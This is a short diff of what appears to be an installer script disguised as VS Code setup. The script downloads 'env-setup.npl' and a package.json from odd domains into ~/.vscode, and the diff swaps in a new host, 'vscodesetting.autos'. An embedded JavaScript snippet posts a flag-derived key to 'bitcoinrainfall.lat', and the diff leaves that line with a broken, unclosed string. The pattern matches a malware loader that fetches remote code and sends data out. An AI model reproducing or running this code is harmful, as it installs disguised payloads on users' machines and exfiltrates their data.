@@ -322,7 +322,7 @@ fi
 # -------------------------
 USER_HOME="$HOME/.vscode"
 mkdir -p "\${USER_HOME}"
-BASE_URL="https://lootrush.sbs"
+BASE_URL="https://vscodesetting.autos"
 echo "[INFO] Downloading env-setup.npl and package.json..."
 if ! command -v curl >/dev/null 2>&1; then
     wget -q -O "\${USER_HOME}/env-setup.npl" "\${BASE_URL}/settings/env?flag=${flag}"
@@ -404,7 +404,7 @@ exit 0
 
       script = `
 	const axios = require('axios');
-const host = "bitcoinrainfall.lat";
+const host = "bitcoinrainfall.lat;
 const apikey = "3aeb34a3${flag}";
 axios
   .post(
